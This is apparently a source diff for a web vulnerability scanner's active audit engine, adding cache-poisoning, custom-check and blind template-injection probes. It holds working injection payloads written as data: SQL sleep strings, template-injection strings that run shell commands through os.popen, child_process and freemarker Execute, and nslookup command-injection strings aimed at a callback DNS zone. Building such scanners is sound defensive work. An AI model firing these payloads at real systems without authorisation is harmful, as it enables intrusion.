@@ -23,6 +23,7 @@ use crate::audit_config::{
 use crate::intruder::{AttackContext, AttackControl};
 use crate::replay::{ReplayOptions, ReplayRequest, replay_with_options};
 use crate::suite::ToolSource;
+use crate::templates::{ActiveScope, AuditTemplate, evaluate_yaml_template};
 
 /// Hard ceiling on probes one audit may send.
 pub const MAX_AUDIT_REQUESTS: usize = 50_000;
@@ -77,10 +78,15 @@ pub enum CheckId {
     HeaderInjection,
     XxeFile,
     OutOfBand,
+    /// Request-level: an unkeyed header or parameter is reflected and served from cache to
+    /// requests without it.
+    CachePoisoning,
+    /// An operator-defined active check (`AuditIssue::custom_id` names it). Not in `ALL`.
+    Custom,
 }
 
 impl CheckId {
-    pub const ALL: [Self; 11] = [
+    pub const ALL: [Self; 12] = [
         Self::SqlError,
         Self::SqlBoolean,
         Self::SqlTime,
@@ -92,6 +98,7 @@ impl CheckId {
         Self::HeaderInjection,
         Self::XxeFile,
         Self::OutOfBand,
+        Self::CachePoisoning,
     ];
 
     #[must_use]
@@ -108,6 +115,8 @@ impl CheckId {
             Self::HeaderInjection => "http_header_injection",
             Self::XxeFile => "xxe",
             Self::OutOfBand => "out_of_band_interaction",
+            Self::CachePoisoning => "web_cache_poisoning",
+            Self::Custom => "custom_check",
         }
     }
 
@@ -125,6 +134,8 @@ impl CheckId {
             Self::HeaderInjection => "HTTP response header injection",
             Self::XxeFile => "XML external entity injection",
             Self::OutOfBand => "Out-of-band interaction (SSRF / blind injection)",
+            Self::CachePoisoning => "Web cache poisoning (unkeyed input)",
+            Self::Custom => "Custom check",
         }
     }
 
@@ -136,9 +147,10 @@ impl CheckId {
             | Self::CommandInjection
             | Self::TemplateInjection
             | Self::XxeFile => "critical",
-            Self::PathTraversal | Self::OutOfBand => "high",
+            Self::PathTraversal | Self::OutOfBand | Self::CachePoisoning => "high",
             Self::XssReflected | Self::HeaderInjection => "medium",
             Self::OpenRedirect => "low",
+            Self::Custom => "medium",
         }
     }
 
@@ -170,6 +182,14 @@ pub struct ActiveAuditConfig {
     /// out-of-band probes.
     #[serde(default)]
     pub oast_callback_base: Option<String>,
+    /// DNS zone answered by a running DNS callback catcher (e.g. `oast.example.com`); out-of-band
+    /// probes then use hosts under it, so a lookup is caught even when HTTP egress is blocked,
+    /// and add `nslookup` command-injection probes.
+    #[serde(default)]
+    pub oast_dns_zone: Option<String>,
+    /// Operator-defined checks with an `active` section.
+    #[serde(default)]
+    pub custom_checks: Vec<AuditTemplate>,
     #[serde(default = "default_delay_secs")]
     pub time_delay_secs: u64,
     #[serde(default = "default_max_requests")]
@@ -195,6 +215,8 @@ impl Default for ActiveAuditConfig {
             checks: Vec::new(),
             test_headers: default_test_headers(),
             oast_callback_base: None,
+            oast_dns_zone: None,
+            custom_checks: Vec::new(),
             time_delay_secs: default_delay_secs(),
             max_requests: default_max_requests(),
         }
@@ -219,6 +241,78 @@ pub struct AuditIssue {
     pub traffic_ids: Vec<i64>,
     /// Finding id the issue was stored under, when persisted.
     pub finding_id: Option<String>,
+    /// Template id of a custom check.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub custom_id: Option<String>,
+}
+
+impl AuditIssue {
+    fn new(check: CheckId, req: &AuditRequest, point: InsertionPoint, found: Found) -> Self {
+        Self {
+            check,
+            title: check.title().to_string(),
+            severity: check.severity().to_string(),
+            confidence: found.confidence,
+            method: req.method.clone(),
+            url: req.url.clone(),
+            insertion_point: point,
+            payload: found.payload,
+            evidence: found.evidence,
+            detail: found.detail,
+            traffic_ids: found.traffic_ids,
+            finding_id: None,
+            custom_id: None,
+        }
+    }
+
+    fn custom(
+        tpl: &AuditTemplate,
+        req: &AuditRequest,
+        point: InsertionPoint,
+        found: Found,
+    ) -> Self {
+        Self {
+            title: tpl.name.clone(),
+            severity: tpl.severity.clone(),
+            custom_id: Some(tpl.id.clone()),
+            ..Self::new(CheckId::Custom, req, point, found)
+        }
+    }
+
+    /// Key for de-duplication, noise suppression and the stored finding's class.
+    fn class(&self) -> String {
+        self.custom_id.as_ref().map_or_else(
+            || self.check.slug().to_string(),
+            |id| format!("custom:{id}"),
+        )
+    }
+}
+
+/// One probe a custom check sent, for the test bench.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "camelCase")]
+pub struct CustomCheckStep {
+    pub insertion_point: Option<String>,
+    pub payload: String,
+    pub method: String,
+    pub url: String,
+    pub status: Option<u16>,
+    pub length: usize,
+    pub matched: bool,
+    pub evidence: String,
+    pub traffic_id: Option<i64>,
+}
+
+#[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "camelCase")]
+pub struct CustomCheckTestReport {
+    pub baseline_status: Option<u16>,
+    /// The unmodified response already matches, so the check is skipped there.
+    pub baseline_matched: bool,
+    pub steps: Vec<CustomCheckStep>,
+    pub issues: Vec<AuditIssue>,
+    pub requests_sent: usize,
+    pub error: Option<String>,
 }
 
 #[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
@@ -546,6 +640,7 @@ pub fn inject(req: &AuditRequest, point: &InsertionPoint, value: &str) -> Option
 
 struct Signatures {
     sql_errors: Vec<Regex>,
+    template_errors: Vec<Regex>,
     unix_passwd: Regex,
     win_ini: Regex,
 }
@@ -582,6 +677,28 @@ static SIGNATURES: LazyLock<Signatures> = LazyLock::new(|| {
         .iter()
         .map(|p| build(p))
         .collect(),
+        template_errors: [
+            r"jinja2\.exceptions\.\w+",
+            r"TemplateSyntaxError",
+            r"Twig[_\\]Error",
+            r"freemarker\.core\.\w+Exception",
+            r"FreeMarker template error",
+            r"org\.apache\.velocity\.exception",
+            r"Liquid::\w*Error",
+            r"Smarty(?:Compiler)?Exception|Smarty error:",
+            r"mako\.exceptions\.\w+",
+            r"tornado\.template\.ParseError",
+            r"org\.thymeleaf\.exceptions\.\w+",
+            r"Parse error on line \d+:[\s\S]{0,200}Expecting",
+            r"\(erb\):\d+: syntax error",
+            r"django\.template\.exceptions\.TemplateSyntaxError",
+            r"pug(?:\.compile)?.*Unexpected token|Error: [^\n]*\.(?:pug|jade):\d+",
+            r"ejs:\d+[\s\S]{0,120}SyntaxError",
+            r"Handlebars[\s\S]{0,80}(?:Parse error|Expecting)",
+        ]
+        .iter()
+        .map(|p| build(p))
+        .collect(),
         unix_passwd: build(r"root:[x*!]?:0:0:"),
         win_ini: build(r"\[fonts\]|; for 16-bit app support"),
     }
@@ -591,12 +708,12 @@ static SIGNATURES: LazyLock<Signatures> = LazyLock::new(|| {
 // Engine
 // ---------------------------------------------------------------------------
 
-struct Probe {
-    status: u16,
-    headers: BTreeMap<String, String>,
-    body: String,
-    duration_ms: u64,
-    traffic_id: i64,
+pub(crate) struct Probe {
+    pub(crate) status: u16,
+    pub(crate) headers: BTreeMap<String, String>,
+    pub(crate) body: String,
+    pub(crate) duration_ms: u64,
+    pub(crate) traffic_id: i64,
 }
 
 impl Probe {
@@ -632,16 +749,33 @@ fn similar(a: &Probe, a_payload: &str, b: &Probe, b_payload: &str) -> bool {
     a.status == b.status && la.abs_diff(lb) <= SIMILARITY_SLACK_BYTES.max(la.max(lb) / 50)
 }
 
-struct Scan<'a, 'c> {
+/// Budgeted, scope-checked, paced sender shared by the audit-style engines.
+pub(crate) struct Scan<'a, 'c> {
     ctx: AttackContext<'a>,
     control: &'c AttackControl,
     budget: usize,
-    sent: usize,
-    exhausted: bool,
+    pub(crate) sent: usize,
+    pub(crate) exhausted: bool,
+}
+
+impl<'a, 'c> Scan<'a, 'c> {
+    pub(crate) const fn new(
+        ctx: AttackContext<'a>,
+        control: &'c AttackControl,
+        budget: usize,
+    ) -> Self {
+        Self {
+            ctx,
+            control,
+            budget,
+            sent: 0,
+            exhausted: false,
+        }
+    }
 }
 
 impl Scan<'_, '_> {
-    async fn send(&mut self, req: &AuditRequest) -> Option<Probe> {
+    pub(crate) async fn send(&mut self, req: &AuditRequest) -> Option<Probe> {
         if self.sent >= self.budget {
             self.exhausted = true;
             return None;
@@ -729,7 +863,7 @@ struct Found {
     traffic_ids: Vec<i64>,
 }
 
-fn canary(seed: &str) -> String {
+pub(crate) fn canary(seed: &str) -> String {
     let digest = Sha256::digest(seed.as_bytes());
     format!("pnt{}", &hex::encode(digest)[..8])
 }
@@ -814,42 +948,23 @@ async fn run_check(
             None
         }
         CheckId::SqlTime => {
-            let delay = cfg.time_delay_secs.clamp(2, 20);
-            let threshold = base.slowest_ms + delay * 1000 * 9 / 10;
-            let templates = [
-                "' AND SLEEP({d})-- -",
-                " AND SLEEP({d})",
-                "' AND (SELECT 1 FROM PG_SLEEP({d}))::text='1",
-                "'||(SELECT PG_SLEEP({d}))||'",
-                "'; WAITFOR DELAY '0:0:{d}'-- -",
-                " WAITFOR DELAY '0:0:{d}'",
-            ];
-            for template in templates {
-                let slow = format!("{v}{}", template.replace("{d}", &delay.to_string()));
-                let probe = scan.probe(req, point, &slow).await?;
-                if probe.duration_ms < threshold {
-                    continue;
-                }
-                let quick = format!("{v}{}", template.replace("{d}", "0"));
-                let control = scan.probe(req, point, &quick).await?;
-                let again = scan.probe(req, point, &slow).await?;
-                if control.duration_ms < threshold && again.duration_ms >= threshold {
-                    return Some(Found {
-                        confidence: Confidence::Firm,
-                        payload: slow,
-                        evidence: Vec::new(),
-                        detail: format!(
-                            "A {delay}s delay instruction took {} ms and {} ms; the same instruction with 0s took {} ms (baseline up to {} ms).",
-                            probe.duration_ms,
-                            again.duration_ms,
-                            control.duration_ms,
-                            base.slowest_ms
-                        ),
-                        traffic_ids: vec![probe.traffic_id, control.traffic_id, again.traffic_id],
-                    });
-                }
-            }
-            None
+            confirmed_delay(
+                scan,
+                cfg,
+                req,
+                point,
+                base,
+                &[
+                    "' AND SLEEP({d})-- -",
+                    " AND SLEEP({d})",
+                    "' AND (SELECT 1 FROM PG_SLEEP({d}))::text='1",
+                    "'||(SELECT PG_SLEEP({d}))||'",
+                    "'; WAITFOR DELAY '0:0:{d}'-- -",
+                    " WAITFOR DELAY '0:0:{d}'",
+                ],
+                "",
+            )
+            .await
         }
         CheckId::XssReflected => {
             let token = canary(&format!("xss{}{}", req.url, point.name));
@@ -981,29 +1096,67 @@ async fn run_check(
         }
         CheckId::TemplateInjection => {
             let expected = "1337";
-            if base.probe.body.contains(expected) {
-                return None;
-            }
-            for template in [
-                "{{7*191}}",
-                "${7*191}",
-                "<%= 7*191 %>",
-                "#{7*191}",
-                "${{7*191}}",
-            ] {
-                let payload = format!("{v}{template}");
-                let probe = scan.probe(req, point, &payload).await?;
-                if probe.body.contains(expected) {
-                    return Some(Found {
-                        confidence: Confidence::Firm,
-                        payload,
-                        evidence: vec![expected.to_string()],
-                        detail: "A template expression sent in this parameter was evaluated by the server.".into(),
-                        traffic_ids: vec![probe.traffic_id],
-                    });
+            if !base.probe.body.contains(expected) {
+                for template in [
+                    "{{7*191}}",
+                    "${7*191}",
+                    "<%= 7*191 %>",
+                    "#{7*191}",
+                    "${{7*191}}",
+                ] {
+                    let payload = format!("{v}{template}");
+                    let probe = scan.probe(req, point, &payload).await?;
+                    if probe.body.contains(expected) {
+                        return Some(Found {
+                            confidence: Confidence::Firm,
+                            payload,
+                            evidence: vec![expected.to_string()],
+                            detail: "A template expression sent in this parameter was evaluated by the server.".into(),
+                            traffic_ids: vec![probe.traffic_id],
+                        });
+                    }
                 }
             }
-            None
+            // Error-based: a syntax polyglot that breaks every common engine's parser.
+            let payload = format!("{v}${{{{<%[%'\"}}}}%\\.");
+            let probe = scan.probe(req, point, &payload).await?;
+            if let Some(m) = SIGNATURES
+                .template_errors
+                .iter()
+                .filter(|re| !re.is_match(&base.probe.body))
+                .find_map(|re| re.find(&probe.body))
+            {
+                return Some(Found {
+                    confidence: Confidence::Firm,
+                    payload,
+                    evidence: vec![m.as_str().to_string()],
+                    detail: "Template syntax sent in this parameter made the server report a template engine parse error, so the value is compiled as a template.".into(),
+                    traffic_ids: vec![probe.traffic_id],
+                });
+            }
+            if cfg.strategy == AuditStrategy::Fast {
+                return None;
+            }
+            // Blind: engine-specific sleeps, confirmed against the same expression with 0s.
+            confirmed_delay(
+                scan,
+                cfg,
+                req,
+                point,
+                base,
+                &[
+                    "{{cycler.__init__.__globals__.os.popen('sleep {d}').read()}}",
+                    "${__import__('time').sleep({d})}",
+                    "<%= sleep({d}) %>",
+                    "{{['sleep {d}']|filter('system')}}",
+                    "${\"freemarker.template.utility.Execute\"?new()(\"sleep {d}\")}",
+                    "{system('sleep {d}')}",
+                    "<%= global.process.mainModule.require('child_process').execSync('sleep {d}') %>",
+                    "#{T(java.lang.Thread).sleep({d}000)}",
+                ],
+                "Blind template injection: ",
+            )
+            .await
         }
         CheckId::OpenRedirect => {
             let lower = point.name.to_ascii_lowercase();
@@ -1094,15 +1247,45 @@ async fn run_check(
             }
             None
         }
+        CheckId::CachePoisoning | CheckId::Custom => None,
         CheckId::OutOfBand => {
-            let base_url = cfg.oast_callback_base.as_deref()?.trim_end_matches('/');
+            let zone = cfg
+                .oast_dns_zone
+                .as_deref()
+                .map(|z| z.trim().trim_matches('.'))
+                .filter(|z| !z.is_empty());
             let token = canary(&format!(
                 "oob{}{}{}",
                 req.url,
                 point.name,
                 oast_tokens.len()
             ));
-            let url = format!("{base_url}/{token}");
+            // A host under the DNS zone shows a fetch as a lookup even when HTTP egress is blocked.
+            let url = match (zone, cfg.oast_callback_base.as_deref()) {
+                (Some(zone), _) => format!("http://{token}.{zone}/"),
+                (None, Some(base)) => format!("{}/{token}", base.trim_end_matches('/')),
+                (None, None) => return None,
+            };
+            if let Some(zone) = zone
+                && point.kind != InsertionKind::Xml
+            {
+                let lookup_token = canary(&format!("{token}cmd"));
+                let host = format!("{lookup_token}.{zone}");
+                let v = &point.base_value;
+                for payload in [
+                    format!("{v}|nslookup {host}|"),
+                    format!("{v}$(nslookup {host})"),
+                    format!("{v}&nslookup {host}&"),
+                ] {
+                    scan.probe(req, point, &payload).await?;
+                }
+                oast_tokens.push((
+                    lookup_token,
+                    CheckId::CommandInjection,
+                    point.clone(),
+                    format!("{v}|nslookup {host}|"),
+                ));
+            }
             if point.kind == InsertionKind::Xml {
                 let body = with_external_entity(&req.body, point, &url)?;
                 scan.send(&AuditRequest {
@@ -1118,6 +1301,364 @@ async fn run_check(
             None
         }
     }
+}
+
+/// Try each template (`{d}` = delay seconds) appended to the value; report the first whose delay
+/// shows twice while the same template with 0 does not.
+#[allow(clippy::too_many_arguments)]
+async fn confirmed_delay(
+    scan: &mut Scan<'_, '_>,
+    cfg: &ActiveAuditConfig,
+    req: &AuditRequest,
+    point: &InsertionPoint,
+    base: &Baseline,
+    templates: &[&str],
+    detail_prefix: &str,
+) -> Option<Found> {
+    let v = &point.base_value;
+    let delay = cfg.time_delay_secs.clamp(2, 20);
+    let threshold = base.slowest_ms + delay * 1000 * 9 / 10;
+    for template in templates {
+        let slow = format!("{v}{}", template.replace("{d}", &delay.to_string()));
+        let probe = scan.probe(req, point, &slow).await?;
+        if probe.duration_ms < threshold {
+            continue;
+        }
+        let quick = format!("{v}{}", template.replace("{d}", "0"));
+        let control = scan.probe(req, point, &quick).await?;
+        let again = scan.probe(req, point, &slow).await?;
+        if control.duration_ms < threshold && again.duration_ms >= threshold {
+            return Some(Found {
+                confidence: Confidence::Firm,
+                payload: slow,
+                evidence: Vec::new(),
+                detail: format!(
+                    "{detail_prefix}A {delay}s delay instruction took {} ms and {} ms; the same instruction with 0s took {} ms (baseline up to {} ms).",
+                    probe.duration_ms, again.duration_ms, control.duration_ms, base.slowest_ms
+                ),
+                traffic_ids: vec![probe.traffic_id, control.traffic_id, again.traffic_id],
+            });
+        }
+    }
+    None
+}
+
+/// Headers caches commonly leave out of the key that apps use to build absolute URLs.
+const UNKEYED_HEADERS: [&str; 5] = [
+    "X-Forwarded-Host",
+    "X-Host",
+    "X-Forwarded-Server",
+    "X-Original-Host",
+    "Forwarded",
+];
+
+/// Query parameters caches commonly strip from the key.
+const UNKEYED_PARAMS: [&str; 3] = ["utm_content", "utm_source", "fbclid"];
+
+/// Request-level cache poisoning probe. Each candidate input gets its own cache-buster so a
+/// poisoned entry is never one real users get: send the input with a canary; if it is reflected,
+/// request the same busted URL without it. The canary coming back proves the response was
+/// cached with the unkeyed input.
+async fn cache_poisoning(
+    scan: &mut Scan<'_, '_>,
+    req: &AuditRequest,
+) -> Option<(Found, InsertionPoint)> {
+    if !req.method.eq_ignore_ascii_case("GET") {
+        return None;
+    }
+    let busted = |tag: &str, extra: Option<(&str, &str)>| -> Option<String> {
+        let mut url = Url::parse(&req.url).ok()?;
+        {
+            let mut pairs = url.query_pairs_mut();
+            pairs.append_pair("pntcb", &canary(&format!("cb{}{tag}", req.url)));
+            if let Some((k, v)) = extra {
+                pairs.append_pair(k, v);
+            }
+        }
+        Some(url.into())
+    };
+    let mut candidates: Vec<(InsertionKind, &str)> = UNKEYED_HEADERS
+        .iter()
+        .map(|h| (InsertionKind::Header, *h))
+        .collect();
+    candidates.extend(UNKEYED_PARAMS.iter().map(|p| (InsertionKind::Query, *p)));
+    for (kind, name) in candidates {
+        let token = canary(&format!("cp{}{name}", req.url));
+        let host = format!("{token}.example");
+        let mut poisoned = req.clone();
+        let (value, clean_url) = match kind {
+            InsertionKind::Header => {
+                let value = if name == "Forwarded" {
+                    format!("host={host}")
+                } else {
+                    host.clone()
+                };
+                poisoned.url = busted(name, None)?;
+                poisoned.headers.insert(name.to_string(), value.clone());
+                (value, poisoned.url.clone())
+            }
+            _ => {
+                poisoned.url = busted(name, Some((name, &host)))?;
+                (host.clone(), busted(name, None)?)
+            }
+        };
+        let probe = scan.send(&poisoned).await?;
+        let reflected =
+            |p: &Probe| p.body.contains(&token) || p.headers.values().any(|v| v.contains(&token));
+        if !reflected(&probe) {
+            continue;
+        }
+        let clean = AuditRequest {
+            url: clean_url,
+            ..req.clone()
+        };
+        let hit = scan.send(&clean).await?;
+        if !reflected(&hit) {
+            continue;
+        }
+        let cache_headers: Vec<String> = [
+            "age",
+            "x-cache",
+            "cf-cache-status",
+            "x-cache-status",
+            "cache-control",
+        ]
+        .iter()
+        .filter_map(|h| hit.header(h).map(|v| format!("{h}: {v}")))
+        .collect();
+        let point = InsertionPoint {
+            kind,
+            name: name.to_string(),
+            base_value: String::new(),
+            position: 0,
+        };
+        return Some((
+            Found {
+                confidence: Confidence::Certain,
+                payload: format!("{name}: {value}"),
+                evidence: std::iter::once(token).chain(cache_headers).collect(),
+                detail: format!(
+                    "{name} is not part of the cache key: a response built with it was cached, and a later request for {} without it got the injected value back. An attacker can serve that response to every visitor of the URL.",
+                    clean.url
+                ),
+                traffic_ids: vec![probe.traffic_id, hit.traffic_id],
+            },
+            point,
+        ));
+    }
+    None
+}
+
+/// Store and announce `issue` unless the noise reducer suppresses its class on this origin.
+fn emit_issue(
+    ctx: AttackContext<'_>,
+    noise: &mut IssueNoiseReducer,
+    origin: &str,
+    on_event: &mut impl FnMut(AuditEvent),
+    report: &mut AuditReport,
+    mut issue: AuditIssue,
+) {
+    if let NoiseDecision::Suppress { .. } = noise.record_alert(origin, &issue.class()) {
+        return;
+    }
+    issue.finding_id = persist(ctx, &issue);
+    on_event(AuditEvent::Issue {
+        issue: Box::new(issue.clone()),
+    });
+    report.issues.push(issue);
+}
+
+fn scope_of(tpl: &AuditTemplate) -> ActiveScope {
+    tpl.active.as_ref().map(|a| a.scope).unwrap_or_default()
+}
+
+fn template_matches(tpl: &AuditTemplate, random: &str, probe: &Probe) -> (bool, String) {
+    evaluate_yaml_template(
+        &tpl.with_random(random),
+        probe.status,
+        &probe.headers,
+        &probe.body,
+    )
+    .map_or_else(|e| (false, e), |r| (r.matched, r.evidence))
+}
+
+/// Run one custom active check on `req` (request scope) or one insertion point; every probe is
+/// appended to `steps`. Returns the first match.
+async fn custom_check(
+    scan: &mut Scan<'_, '_>,
+    tpl: &AuditTemplate,
+    req: &AuditRequest,
+    point: Option<&InsertionPoint>,
+    base: &Baseline,
+    steps: &mut Vec<CustomCheckStep>,
+) -> Option<(Found, InsertionPoint)> {
+    let active = tpl.active.as_ref()?;
+    if active.baseline_must_not_match
+        && template_matches(tpl, &canary(&format!("{}baseline", tpl.id)), &base.probe).0
+    {
+        return None;
+    }
+    let seed = format!(
+        "{}{}{}",
+        tpl.id,
+        req.url,
+        point.map_or("", |p| p.name.as_str())
+    );
+    let probes: Vec<(AuditRequest, String, String, InsertionPoint)> = match (active.scope, point) {
+        (ActiveScope::InsertionPoint, Some(point)) => active
+            .payloads
+            .iter()
+            .enumerate()
+            .filter_map(|(i, payload)| {
+                let random = canary(&format!("{seed}{i}"));
+                let value = payload
+                    .replace("{{base}}", &point.base_value)
+                    .replace("{{random}}", &random);
+                Some((inject(req, point, &value)?, value, random, point.clone()))
+            })
+            .collect(),
+        (ActiveScope::Request, None) => {
+            let url = Url::parse(&req.url).ok()?;
+            active
+                .requests
+                .iter()
+                .enumerate()
+                .map(|(i, spec)| {
+                    let random = canary(&format!("{seed}{i}"));
+                    let path = spec
+                        .path
+                        .replace("{{path}}", url.path())
+                        .replace("{{random}}", &random);
+                    let mut target = url.clone();
+                    let (p, q) = path
+                        .split_once('?')
+                        .map_or((path.as_str(), None), |(p, q)| (p, Some(q)));
+                    target.set_path(p);
+                    target.set_query(q);
+                    let mut headers = req.headers.clone();
+                    headers.retain(|k, _| !k.eq_ignore_ascii_case("content-length"));
+                    for (k, v) in &spec.headers {
+                        headers.retain(|old, _| !old.eq_ignore_ascii_case(k));
+                        headers.insert(k.clone(), v.replace("{{random}}", &random));
+                    }
+                    let probe = AuditRequest {
+                        method: spec.method.clone().unwrap_or_else(|| req.method.clone()),
+                        url: target.into(),
+                        headers,
+                        body: spec
+                            .body
+                            .as_ref()
+                            .map_or_else(|| req.body.clone(), |b| b.replace("{{random}}", &random)),
+                    };
+                    let point = InsertionPoint {
+                        kind: InsertionKind::PathSegment,
+                        name: path.clone(),
+                        base_value: String::new(),
+                        position: 0,
+                    };
+                    (probe, path, random, point)
+                })
+                .collect()
+        }
+        _ => return None,
+    };
+    for (probe_req, payload, random, point) in probes {
+        let probe = scan.send(&probe_req).await;
+        let (matched, evidence) = probe.as_ref().map_or((false, String::new()), |p| {
+            template_matches(tpl, &random, p)
+        });
+        steps.push(CustomCheckStep {
+            insertion_point: (active.scope == ActiveScope::InsertionPoint)
+                .then(|| point.name.clone()),
+            payload: payload.clone(),
+            method: probe_req.method.clone(),
+            url: probe_req.url.clone(),
+            status: probe.as_ref().map(|p| p.status),
+            length: probe.as_ref().map_or(0, |p| p.body.len()),
+            matched,
+            evidence: evidence.clone(),
+            traffic_id: probe.as_ref().map(|p| p.traffic_id),
+        });
+        let probe = probe?;
+        if matched {
+            return Some((
+                Found {
+                    confidence: Confidence::Firm,
+                    payload,
+                    evidence: vec![evidence],
+                    detail: if tpl.description.is_empty() {
+                        format!("Custom check '{}' matched the probe response.", tpl.name)
+                    } else {
+                        tpl.description.clone()
+                    },
+                    traffic_ids: vec![probe.traffic_id],
+                },
+                point,
+            ));
+        }
+    }
+    None
+}
+
+/// Test bench: run one custom active check against one request and report every probe. Nothing
+/// is stored as a finding.
+pub async fn test_custom_check(
+    tpl: &AuditTemplate,
+    req: &AuditRequest,
+    test_headers: &[String],
+    ctx: AttackContext<'_>,
+    control: &AttackControl,
+) -> CustomCheckTestReport {
+    let mut report = CustomCheckTestReport::default();
+    if tpl.active.is_none() {
+        report.error =
+            Some("This check has no active section; it only runs over recorded traffic.".into());
+        return report;
+    }
+    if let PolicyDecision::Deny { reason } | PolicyDecision::RequireApproval { reason } = ctx
+        .policy
+        .evaluate_action_risk(ActionRisk::Active, "custom_check_test")
+    {
+        report.error = Some(reason);
+        return report;
+    }
+    let mut scan = Scan::new(ctx, control, 500);
+    let Some(base) = scan.baseline(req).await else {
+        report.error = Some("The baseline request failed or is out of scope".into());
+        return report;
+    };
+    report.baseline_status = Some(base.probe.status);
+    report.baseline_matched =
+        template_matches(tpl, &canary(&format!("{}baseline", tpl.id)), &base.probe).0;
+    let points: Vec<Option<InsertionPoint>> = if scope_of(tpl) == ActiveScope::Request {
+        vec![None]
+    } else {
+        insertion_points(req, test_headers, usize::MAX)
+            .into_iter()
+            .map(Some)
+            .collect()
+    };
+    for point in points {
+        if control.is_stopped() || scan.exhausted {
+            break;
+        }
+        if let Some((found, point)) = custom_check(
+            &mut scan,
+            tpl,
+            req,
+            point.as_ref(),
+            &base,
+            &mut report.steps,
+        )
+        .await
+        {
+            report
+                .issues
+                .push(AuditIssue::custom(tpl, req, point, found));
+        }
+    }
+    report.requests_sent = scan.sent;
+    report
 }
 
 fn script_context(body: &str, needle: &str) -> bool {
@@ -1156,7 +1697,8 @@ fn persist(ctx: AttackContext<'_>, issue: &AuditIssue) -> Option<String> {
     let param: String =
         url::form_urlencoded::byte_serialize(issue.insertion_point.name.as_bytes()).collect();
     let endpoint = format!("{}?{param}=", parsed.path());
-    let fingerprint = compute_finding_fingerprint(issue.check.slug(), &asset, &endpoint);
+    let class = issue.class();
+    let fingerprint = compute_finding_fingerprint(&class, &asset, &endpoint);
     let id = format!("scan-{}", fingerprint.chars().take(16).collect::<String>());
     let summary = format!(
         "{}\n\nURL: {} {}\nInsertion point: {:?} `{}`\nPayload: {}\nConfidence: {:?}\nEvidence: {}\nProof traffic: {}",
@@ -1183,7 +1725,7 @@ fn persist(ctx: AttackContext<'_>, issue: &AuditIssue) -> Option<String> {
         id,
         title: format!("{} in `{}`", issue.title, issue.insertion_point.name),
         severity: issue.severity.clone(),
-        vuln_class: issue.check.slug().to_string(),
+        vuln_class: class,
         status: "candidate".into(),
         asset_id: Some(asset),
         traffic_id: issue.traffic_ids.first().copied(),
@@ -1231,14 +1773,13 @@ where
         .filter(|c| cfg.checks.is_empty() || cfg.checks.contains(c))
         .filter(|c| !(c.is_timing() && cfg.strategy == AuditStrategy::Fast))
         .collect();
-    let mut scan = Scan {
-        ctx,
-        control,
-        budget: cfg.max_requests.clamp(1, MAX_AUDIT_REQUESTS),
-        sent: 0,
-        exhausted: false,
-    };
+    let mut scan = Scan::new(ctx, control, cfg.max_requests.clamp(1, MAX_AUDIT_REQUESTS));
     let mut oast_tokens = Vec::new();
+    let custom: Vec<&AuditTemplate> = cfg
+        .custom_checks
+        .iter()
+        .filter(|t| t.active.is_some())
+        .collect();
     let mut seen_requests = std::collections::BTreeSet::new();
 
     'items: for (index, req) in requests.iter().enumerate() {
@@ -1269,38 +1810,72 @@ where
             report.items_done += 1;
             continue;
         };
+        if checks.contains(&CheckId::CachePoisoning)
+            && let Some((found, point)) = cache_poisoning(&mut scan, req).await
+        {
+            emit_issue(
+                ctx,
+                &mut noise,
+                &origin,
+                &mut on_event,
+                &mut report,
+                AuditIssue::new(CheckId::CachePoisoning, req, point, found),
+            );
+        }
+        for tpl in custom
+            .iter()
+            .filter(|t| scope_of(t) == ActiveScope::Request)
+        {
+            if let Some((found, point)) =
+                custom_check(&mut scan, tpl, req, None, &base, &mut Vec::new()).await
+            {
+                emit_issue(
+                    ctx,
+                    &mut noise,
+                    &origin,
+                    &mut on_event,
+                    &mut report,
+                    AuditIssue::custom(tpl, req, point, found),
+                );
+            }
+        }
         for point in &points {
             for &check in &checks {
                 if control.is_stopped() || scan.exhausted {
                     break 'items;
                 }
-                let Some(found) =
+                if let Some(found) =
                     run_check(&mut scan, check, cfg, req, point, &base, &mut oast_tokens).await
-                else {
-                    continue;
-                };
-                if let NoiseDecision::Suppress { .. } = noise.record_alert(&origin, check.slug()) {
-                    continue;
+                {
+                    emit_issue(
+                        ctx,
+                        &mut noise,
+                        &origin,
+                        &mut on_event,
+                        &mut report,
+                        AuditIssue::new(check, req, point.clone(), found),
+                    );
                 }
-                let mut issue = AuditIssue {
-                    check,
-                    title: check.title().to_string(),
-                    severity: check.severity().to_string(),
-                    confidence: found.confidence,
-                    method: req.method.clone(),
-                    url: req.url.clone(),
-                    insertion_point: point.clone(),
-                    payload: found.payload,
-                    evidence: found.evidence,
-                    detail: found.detail,
-                    traffic_ids: found.traffic_ids,
-                    finding_id: None,
-                };
-                issue.finding_id = persist(ctx, &issue);
-                on_event(AuditEvent::Issue {
-                    issue: Box::new(issue.clone()),
-                });
-                report.issues.push(issue);
+            }
+            for tpl in custom
+                .iter()
+                .filter(|t| scope_of(t) == ActiveScope::InsertionPoint)
+            {
+                if control.is_stopped() || scan.exhausted {
+                    break 'items;
+                }
+                if let Some((found, point)) =
+                    custom_check(&mut scan, tpl, req, Some(point), &base, &mut Vec::new()).await
+                {
+                    emit_issue(
+                        ctx,
+                        &mut noise,
+                        &origin,
+                        &mut on_event,
+                        &mut report,
+                        AuditIssue::custom(tpl, req, point, found),
+                    );
+                }
             }
             on_event(AuditEvent::Progress {
                 requests_sent: scan.sent,
@@ -1325,23 +1900,28 @@ where
                     .find(|r| insertion_points(r, &cfg.test_headers, usize::MAX).contains(&point))
                     .cloned()
                     .unwrap_or_else(|| requests[0].clone());
-                let mut issue = AuditIssue {
+                let mut issue = AuditIssue::new(
                     check,
-                    title: check.title().to_string(),
-                    severity: check.severity().to_string(),
-                    confidence: Confidence::Certain,
-                    method: req.method.clone(),
-                    url: req.url.clone(),
-                    insertion_point: point,
-                    payload: url,
-                    evidence: vec![token],
-                    detail: format!(
-                        "The server made a {} request for {} to the callback catcher from {}.",
-                        hit.method, hit.path, hit.remote_addr
-                    ),
-                    traffic_ids: Vec::new(),
-                    finding_id: None,
-                };
+                    &req,
+                    point,
+                    Found {
+                        confidence: Confidence::Certain,
+                        payload: url,
+                        evidence: vec![token],
+                        detail: if hit.label == "dns" {
+                            format!(
+                                "The server looked up {} ({}) at the DNS callback catcher from {}.",
